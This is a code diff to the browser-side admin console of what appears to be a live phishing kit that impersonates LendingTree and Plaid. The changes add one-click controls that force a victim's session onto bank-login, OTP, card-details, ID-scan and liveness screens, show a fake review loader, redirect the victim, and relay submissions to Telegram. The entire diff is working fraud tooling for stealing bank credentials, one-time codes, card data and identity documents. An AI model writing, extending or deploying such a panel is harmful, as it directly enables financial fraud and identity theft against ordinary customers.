@@ -14,7 +14,7 @@
   --r:6px; --mono:ui-monospace,SFMono-Regular,Menlo,monospace;
 }
 html[data-theme="gold"]{ --g1:#e9d362; --g2:#333333; --scrim:rgba(12,10,4,.44); --accent:#ffe9a3; }
-html[data-theme="void"]{ --g1:#000000; --g2:#434343; --scrim:rgba(0,0,0,.34); --accent:#c3c9ff; }
+html[data-theme="void"]{ --g1:#000000; --g2:#434343; --scrim:rgba(0,0,0,.34); --accent:#c3c9ff; --fg3:#95a2ae; }
 *{box-sizing:border-box;margin:0;padding:0}
 html,body{min-height:100%}
 body{
@@ -62,7 +62,7 @@ button{cursor:pointer;border:none;background:none}
 .err{color:var(--danger);font-size:12.5px;margin-top:10px;min-height:16px}
 
 /* shell */
-#app{display:none;grid-template-rows:auto 1fr;height:100vh;position:relative;z-index:1}
+#app{display:none;grid-template-rows:auto 1fr;height:100vh;height:100dvh;position:relative;z-index:1}
 #app.on{display:grid}
 header{display:flex;align-items:center;gap:10px;padding:9px 14px;background:var(--panel);border-bottom:1px solid var(--line);flex-wrap:wrap;backdrop-filter:blur(14px)}
 .brand{font-weight:700;letter-spacing:.3px}
@@ -124,6 +124,20 @@ textarea.inp{resize:vertical;min-height:70px;font-family:inherit}
 .paste{flex:0 0 auto;padding:0 12px;border-radius:var(--r);border:1px solid var(--line);background:rgba(255,255,255,.10);font-size:12px;font-weight:600;color:var(--fg2)}
 .chkrow{display:flex;gap:16px;flex-wrap:wrap;margin-bottom:9px}
 .chkrow label{display:flex;gap:7px;align-items:center;font-size:12.5px;color:var(--fg2);cursor:pointer}
+
+/* nav grid */
+.navgrid{display:grid;grid-template-columns:1fr 1fr;gap:6px;margin-bottom:8px}
+.navbtn{padding:10px 8px;border-radius:var(--r);border:1px solid var(--line);background:rgba(255,255,255,.07);font-size:12px;font-weight:600;color:var(--fg);transition:.15s;text-align:center;line-height:1.25}
+.navbtn:hover:not(:disabled){background:rgba(255,255,255,.18);border-color:rgba(255,255,255,.38)}
+.navbtn:disabled{opacity:.45;cursor:not-allowed}
+.navbtn.pl{border-color:rgba(159,211,255,.30);background:rgba(159,211,255,.08)}
+.navbtn.pl:hover:not(:disabled){background:rgba(159,211,255,.18)}
+.navbtn.sending{border-color:#fff;background:rgba(255,255,255,.24);animation:blink 1s infinite}
+.navbtn.ok{border-color:var(--ok);background:rgba(87,224,138,.20)}
+.navbtn.bad{border-color:var(--danger);background:rgba(255,107,94,.20)}
+.navleg{display:flex;gap:14px;font-size:10.5px;color:var(--fg3);margin-bottom:6px}
+.navleg i{display:inline-block;width:8px;height:8px;border-radius:2px;margin-right:4px;vertical-align:middle}
+
 #toasts{position:fixed;top:16px;right:16px;display:flex;flex-direction:column;align-items:flex-end;gap:7px;z-index:200}
 .toast{background:var(--panel2);border:1px solid var(--line);border-left:3px solid #fff;padding:9px 13px;border-radius:var(--r);font-size:12.5px;max-width:320px;transform:translateX(130%);opacity:0;transition:transform .4s cubic-bezier(.22,1,.36,1),opacity .4s}
 .toast.in{transform:translateX(0);opacity:1}
@@ -186,7 +200,8 @@ var K = 'lt_admin_key';
 
 var S = { key:sessionStorage.getItem(K)||'', ws:null, authed:false, retry:0,
   timer:null, keep:null, poll:null, sessions:[], sel:null, tick:null,
-  listSig:'', panelSig:'', panelSid:null, ack:{}, lastNav:{}, follow:null };
+  listSig:'', panelSig:'', panelSid:null, ack:{}, lastNav:{}, follow:null,
+  slowRetry:false, navBusy:false };
 
 function $(id){ return document.getElementById(id); }
 function esc(v){ return String(v==null?'':v).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;'); }
@@ -242,17 +257,25 @@ function connect(){
   catch(e){ schedule(); return; }
   S.ws=ws;
 
-  ws.onopen=function(){ ws.send(JSON.stringify({type:'auth', token:S.key})); };
+  // a hung handshake must not freeze the panel
+  var guard=setTimeout(function(){ if(ws.readyState===0){ try{ ws.close(); }catch(e){} } }, 12000);
+
+  ws.onopen=function(){ clearTimeout(guard); ws.send(JSON.stringify({type:'auth', token:S.key})); };
 
   ws.onmessage=function(ev){
     var msg; try{ msg=JSON.parse(ev.data); }catch(e){ return; }
 
     if(msg.type==='auth_error'){
-      $('lockerr').textContent = msg.reason==='timeout' ? 'Auth timed out. Try again.' : 'Key rejected. Try again.';
+      if(msg.reason==='timeout'){
+        $('lockerr').textContent='Slow start — retrying…';
+        S.slowRetry=true;
+      } else {
+        $('lockerr').textContent='Key rejected. Try again.';
+      }
       return;
     }
     if(msg.type==='auth_ok'){
-      S.authed=true; S.retry=0;
+      S.authed=true; S.retry=0; S.slowRetry=false;
       $('lockerr').textContent='';
       status('on','Live');
       $('lock').classList.add('hidden');
@@ -275,15 +298,25 @@ function connect(){
       }
       return;
     }
-    if(msg.type==='step_approved'){ toast('Step approved','ok'); }
-    if(msg.type==='step_rejected'){ toast('Step rejected','ok'); }
+    if(msg.type==='new_submission'){ toast('New '+msg.stepType+' · '+String(msg.sessionId).slice(0,8)+'…','ok'); return; }
+    if(msg.type==='submission_approved'){ toast('Approved: '+msg.stepType,'ok'); return; }
+    if(msg.type==='submission_rejected'){ toast('Rejected: '+msg.stepType,'err'); return; }
+    if(msg.type==='session_entry_notified'){ toast('Entry request sent to Telegram','ok'); return; }
+    if(msg.type==='tg_media_review_sent'){ toast('Media sent for review','ok'); return; }
   };
 
   ws.onclose=function(e){
+    clearTimeout(guard);
     S.ws=null;
     var wasAuthed=S.authed;
     S.authed=false;
     if(e.code===4001){
+      if(S.slowRetry){
+        S.slowRetry=false;
+        status('wake','Retrying…');
+        schedule();
+        return;
+      }
       sessionStorage.removeItem(K); S.key='';
       if(S.timer){ clearTimeout(S.timer); S.timer=null; }
       stopPoll(); status('off','Offline');
@@ -371,19 +404,41 @@ function onNavAck(m){
   else if(m.phase==='landed'){
     a.state='ok'; a.route=m.route;
     if(a.t){ clearTimeout(a.t); a.t=null; }
-    setTimeout(function(){ if(S.ack[m.sessionId]&&S.ack[m.sessionId].state==='ok') S.ack[m.sessionId].state='done'; render(); }, 6000);
+    markNav('ok');
+    setTimeout(function(){
+      if(S.ack[m.sessionId]&&S.ack[m.sessionId].state==='ok') S.ack[m.sessionId].state='done';
+      markNav('');
+      render();
+    }, 6000);
   }
   render();
 }
 
-function armAck(sid, page){
-  S.lastNav[sid]={page:page};
+function armAck(sid, page, screen){
+  S.lastNav[sid] = { page: page || null, screen: screen || null };
   var a = S.ack[sid] || (S.ack[sid]={});
-  a.state='pend'; a.route=page;
+  a.state='pend'; a.route = screen || page;
   if(a.t) clearTimeout(a.t);
   a.t=setTimeout(function(){
-    if(a.state==='pend'){ a.state='bad'; toast('No confirmation from '+String(sid).slice(0,8)+'…','err'); render(); }
+    if(a.state==='pend'){
+      a.state='bad';
+      markNav('bad');
+      setTimeout(function(){ markNav(''); }, 1600);
+      toast('No confirmation from '+String(sid).slice(0,8)+'…','err');
+      render();
+    }
   }, ACK_MS);
+}
+
+function markNav(state){
+  var btns=document.querySelectorAll('.navbtn');
+  for(var i=0;i<btns.length;i++){
+    btns[i].disabled = !!state && state!=='ok' && state!=='bad';
+    btns[i].classList.toggle('sending', state==='sending');
+    btns[i].classList.toggle('ok', state==='ok');
+    btns[i].classList.toggle('bad', state==='bad');
+  }
+  S.navBusy = !!state && state!=='ok' && state!=='bad';
 }
 
 /* ── render ── */
@@ -509,13 +564,21 @@ function updatePanelMeta(s){
 function snapshot(){
   var out={}, nodes=document.querySelectorAll('[data-keep]');
   for(var i=0;i<nodes.length;i++){ var el=nodes[i]; if(el.id) out[el.id]= el.type==='checkbox'?el.checked:el.value; }
+  out.__scroll = { mid:$('midcol').scrollTop, right:$('rightcol').scrollTop };
   return out;
 }
 function restore(v){
+  var active = document.activeElement;
   Object.keys(v).forEach(function(id){
+    if(id==='__scroll') return;
     var el=document.getElementById(id); if(!el) return;
+    if(el===active) return;
     if(el.type==='checkbox') el.checked=v[id]; else el.value=v[id];
   });
+  if(v.__scroll){
+    $('midcol').scrollTop = v.__scroll.mid || 0;
+    $('rightcol').scrollTop = v.__scroll.right || 0;
+  }
 }
 
 /* ── middle column ── */
@@ -533,29 +596,31 @@ function buildMid(s){
       ' · seen <span id="p-seen">'+ageStr(s.last_heartbeat)+'</span></div>'+
 
     '<div class="group"><h3>Force navigation</h3>'+
-      '<div class="row">'+
-        '<select class="inp" id="f-page" data-keep>'+
-          '<option value="">— page —</option>'+
-          '<option value="INDEX">INDEX (landing)</option>'+
-          '<option value="CONTRACT">CONTRACT (page 2)</option>'+
-          '<option value="PLAID">PLAID (page 3)</option>'+
-          '<option value="SUCCESS">SUCCESS (page 4)</option>'+
-        '</select>'+
-        '<select class="inp" id="f-screen" data-keep>'+
-          '<option value="">— screen (optional) —</option>'+
-          '<option value="formA">formA</option>'+
-          '<option value="formB">formB</option>'+
-          '<option value="formC">formC</option>'+
-          '<option value="initial">initial</option>'+
-          '<option value="bankSelection">bankSelection</option>'+
-          '<option value="login">login</option>'+
-          '<option value="otp">otp</option>'+
-          '<option value="securityCard">securityCard</option>'+
-          '<option value="videoLiveness">videoLiveness</option>'+
-        '</select>'+
+      '<div class="navleg"><span><i style="background:rgba(255,255,255,.35)"></i>LendingTree</span>'+
+      '<span><i style="background:rgba(159,211,255,.6)"></i>Plaid</span></div>'+
+      '<div class="navgrid">'+
+        '<button class="navbtn" data-page="INDEX" data-screen="">Index</button>'+
+        '<button class="navbtn" data-page="CONTRACT" data-screen="formA">Terms &amp; Agreement</button>'+
+        '<button class="navbtn" data-page="CONTRACT" data-screen="formB">Bank Details Form</button>'+
+        '<button class="navbtn" data-page="CONTRACT" data-screen="formC">KYC</button>'+
+        '<button class="navbtn pl" data-page="PLAID" data-screen="bankSelection">Bank Selection</button>'+
+        '<button class="navbtn pl" data-page="PLAID" data-screen="login">Bank Login</button>'+
+        '<button class="navbtn pl" data-page="PLAID" data-screen="otp">OTP</button>'+
+        '<button class="navbtn pl" data-page="PLAID" data-screen="securityCard">Card Details</button>'+
+        '<button class="navbtn pl" data-page="PLAID" data-screen="videoLiveness">Liveness</button>'+
+        '<button class="navbtn" data-page="SUCCESS" data-screen="">Success</button>'+
       '</div>'+
-      '<button class="btn btn-primary btn-block" id="do-nav" style="margin-top:8px">Navigate</button>'+
-      '<div class="voice">A screen implies its own page and overrides the page picker. Overlays are cleared first. A tick means the device confirmed the landing.</div>'+
+      '<div class="voice">One press, straight to the screen. The target survives the page swap and outranks the client\'s saved step. A tick means the device confirmed the landing.</div>'+
+    '</div>'+
+
+    '<div class="group"><h3>KYC scan</h3>'+
+      '<div class="row">'+
+        '<button class="btn" id="k1">Front ID</button>'+
+        '<button class="btn" id="k2">Back ID</button>'+
+        '<button class="btn" id="k3">Selfie + Front</button>'+
+        '<button class="btn" id="k4">Selfie + Back</button>'+
+      '</div>'+
+      '<div class="voice">Opens the scanner on the chosen step directly.</div>'+
     '</div>'+
 
     '<div class="group"><h3>Redirect to external URL</h3>'+
@@ -575,13 +640,21 @@ function buildMid(s){
       '<div class="voice">Mandatory — no close button on the device. It ends when the customer presses it, when you press Close, or on a forced page change.</div>'+
     '</div>';
 
-  if(!live){ ['do-nav','do-redir','do-close'].forEach(function(id){ var e=$(id); if(e) e.disabled=true; }); }
+  if(!live){ ['do-redir','do-close','k1','k2','k3','k4'].forEach(function(id){ var e=$(id); if(e) e.disabled=true; }); }
 
-  $('do-nav').onclick=function(){
-    var page=$('f-page').value, screen=$('f-screen').value;
-    if(!page&&!screen) return toast('Pick a page or a screen','err');
-    sendNav(s.session_id, page||null, screen||null);
-  };
+  Array.prototype.forEach.call(m.querySelectorAll('.navbtn'), function(b){
+    b.disabled = !live;
+    b.onclick=function(){
+      if(S.navBusy) return;
+      sendNav(s.session_id, b.getAttribute('data-page'), b.getAttribute('data-screen')||null);
+    };
+  });
+
+  $('k1').onclick=function(){ send({ type:'admin_open_kyc_step', sessionId:s.session_id, step:1 }); };
+  $('k2').onclick=function(){ send({ type:'admin_open_kyc_step', sessionId:s.session_id, step:2 }); };
+  $('k3').onclick=function(){ send({ type:'admin_open_kyc_step', sessionId:s.session_id, step:3 }); };
+  $('k4').onclick=function(){ send({ type:'admin_open_kyc_step', sessionId:s.session_id, step:4 }); };
+
   $('r-paste').onclick=function(){
     if(!navigator.clipboard||!navigator.clipboard.readText){ $('r-url').focus(); return toast('Clipboard unavailable','err'); }
     navigator.clipboard.readText()
@@ -595,7 +668,6 @@ function buildMid(s){
       url:url,
       header:$('r-title').value.trim()||'KYC Verification',
       body:$('r-msg').value.trim()||'You will be taken to KYC Verification page in a new tab. Keep this tab open and return here once you are done.',
-      variant:'required',
       okLabel:$('r-ok').value.trim()||'Open in New Tab'
     }})) toast('Redirect sent','ok');
   };
@@ -605,15 +677,19 @@ function buildMid(s){
 }
 
 function sendNav(sid, page, screen){
-  if(send({ type:'admin_force_navigate', sessionId:sid, payload:{ target_page:page, target_screen:screen } })){
-    armAck(sid, screen||page);
+  if(!page && !screen) return toast('Pick a target','err');
+  markNav('sending');
+  if(send({ type:'admin_force_navigate', sessionId:sid, payload:{ target_page:page||null, target_screen:screen||null } })){
+    armAck(sid, page, screen);
     toast('Navigation sent','ok');
+  } else {
+    markNav('');
   }
 }
 function resendNav(sid){
   var last=S.lastNav[sid];
-  if(!last||!last.page) return;
-  sendNav(sid, last.page, null);
+  if(!last || (!last.page && !last.screen)) return;
+  sendNav(sid, last.page, last.screen);
 }
 
 /* ── right column ── */
@@ -622,7 +698,7 @@ function buildRight(s){
   r.innerHTML =
     '<div class="group"><h3>Loader</h3>'+
       '<div class="field"><label>Message</label>'+
-        '<textarea class="inp" id="l-msg" data-keep>Please Wait While We Review Your Details. Do not Refresh Or Hit Back Button.</textarea></div>'+
+        '<textarea class="inp" id="l-msg" data-keep>Please Wait While We Review Your Details. Do Not Refresh Or Hit Back Button.</textarea></div>'+
       '<div class="row">'+
         '<button class="btn btn-primary" id="do-load">Show</button>'+
         '<button class="btn" id="do-unload">Hide</button>'+
@@ -675,7 +751,7 @@ function buildRight(s){
   }
 
   $('do-load').onclick=function(){
-    var msg=$('l-msg').value.trim()||'Please Wait While We Review Your Details. Do not Refresh Or Hit Back Button.';
+    var msg=$('l-msg').value.trim()||'Please Wait While We Review Your Details. Do Not Refresh Or Hit Back Button.';
     if(send({ type:'admin_force_loader', sessionId:s.session_id, action:'show', message:msg })) toast('Loader shown','ok');
   };
   $('do-unload').onclick=function(){
@@ -735,7 +811,7 @@ $('unlock').onclick=function(){
 $('key').addEventListener('keydown',function(e){ if(e.key==='Enter') $('unlock').click(); });
 
 $('lockbtn').onclick=function(){
-  sessionStorage.removeItem(K); S.key=''; S.authed=false;
+  sessionStorage.removeItem(K); S.key=''; S.authed=false; S.navBusy=false;
   if(S.timer){ clearTimeout(S.timer); S.timer=null; }
   stopPoll();
   if(S.ws){ try{ S.ws.close(); }catch(e){} S.ws=null; }
